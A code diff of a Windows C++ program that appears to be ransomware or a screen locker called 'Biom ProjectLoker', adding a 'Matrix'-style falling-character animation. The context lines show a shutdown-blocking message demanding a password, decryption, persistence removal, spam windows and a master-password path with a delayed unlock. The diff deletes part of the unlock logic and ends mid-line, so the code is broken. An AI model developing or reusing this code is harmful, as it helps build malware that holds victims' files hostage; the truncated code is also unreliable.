@@ -52,6 +52,10 @@ static bool g_rce_active = true;
 static bool g_awaiting_text = false;
 static std::wstring g_overlay_text = L"";
 
+// Для матрицы
+struct MatrixDrop { int x, y; std::string text; };
+static std::vector<MatrixDrop> g_matrix;
+
 std::string WideToAnsi(const std::wstring& wstr) {
     if (wstr.empty()) return std::string();
     int size = WideCharToMultiByte(CP_ACP, 0, wstr.c_str(), (int)wstr.size(), nullptr, 0, nullptr, nullptr);
@@ -352,6 +356,16 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     switch (m) {
     case WM_CREATE: {
         ShutdownBlockReasonCreate(h, L"Biom ProjectLoker защищает ваши файлы. Введите пароль.");
+        // Инициализация матрицы
+        srand((unsigned)time(NULL));
+        for (int i = 0; i < 50; i++) {
+            MatrixDrop drop;
+            drop.x = rand() % 800;
+            drop.y = rand() % 600;
+            drop.text = "";
+            for (int j = 0; j < 20; j++) drop.text += (char)(33 + rand() % 94);
+            g_matrix.push_back(drop);
+        }
         return 0;
     }
     case WM_QUERYENDSESSION: {
@@ -387,12 +401,4 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
                     std::this_thread::sleep_for(std::chrono::milliseconds(100));
                     DecryptAllRoots(); RemovePersistence(); StopMusic();
                     HWND hSpam = FindWindowExW(nullptr, nullptr, SPAM_CLASS, nullptr);
-                    while (hSpam) { HWND next = FindWindowExW(nullptr, hSpam, SPAM_CLASS, nullptr); DestroyWindow(hSpam); hSpam = next; }
-                    g_unlocked = true; g_running = false;
-                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
-                }).detach();
-            } else if (pass == MASTER_PASSWORD) {
-                g_decrypting = true; g_delay_seconds = 600;
-                std::thread([]{
-                    std::this_thread::sleep_for(std::chrono::seconds(600));
-                
+                    while (hSpam) { HWND next
